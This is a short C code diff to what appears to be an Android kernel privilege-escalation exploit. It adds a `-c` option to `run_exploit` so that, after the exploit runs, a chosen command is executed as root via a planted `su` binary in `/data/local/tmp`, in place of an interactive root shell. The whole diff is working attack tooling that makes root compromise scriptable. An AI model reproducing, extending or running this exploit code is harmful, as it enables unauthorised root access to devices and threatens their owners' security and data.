@@ -179,8 +179,14 @@ void run_main_route_threads(void) {
 }
 
 int run_exploit(int argc, char **argv) {
-  (void)argc;
-  (void)argv;
+  /* Optional `-c <cmd>`: after the exploit, hand off to `su -c <cmd>`
+   * instead of the interactive su shell, so the command runs as root and
+   * its output is printed to stdout (same semantics as `su -c`). */
+  const char *su_cmd = NULL;
+  if (argc >= 3 && strcmp(argv[1], "-c") == 0) {
+    su_cmd = argv[2];
+    pr_info("su -c mode cmd='%s'\n", su_cmd);
+  }
 
   ksym_config_init();
   disable_rseq_for_thread();
@@ -221,8 +227,13 @@ int run_exploit(int argc, char **argv) {
   }
   if (p > 0) {
     return 0;
+  }
+
+  if (su_cmd) {
+    pr_success("executing as root: %s\n", su_cmd);
+    execl("/data/local/tmp/su", "su", "-c", su_cmd, (char *)NULL);
   } else {
-    execl("/data/local/tmp/su", "su", NULL);
+    execl("/data/local/tmp/su", "su", (char *)NULL);
   }
   return 0;
 }
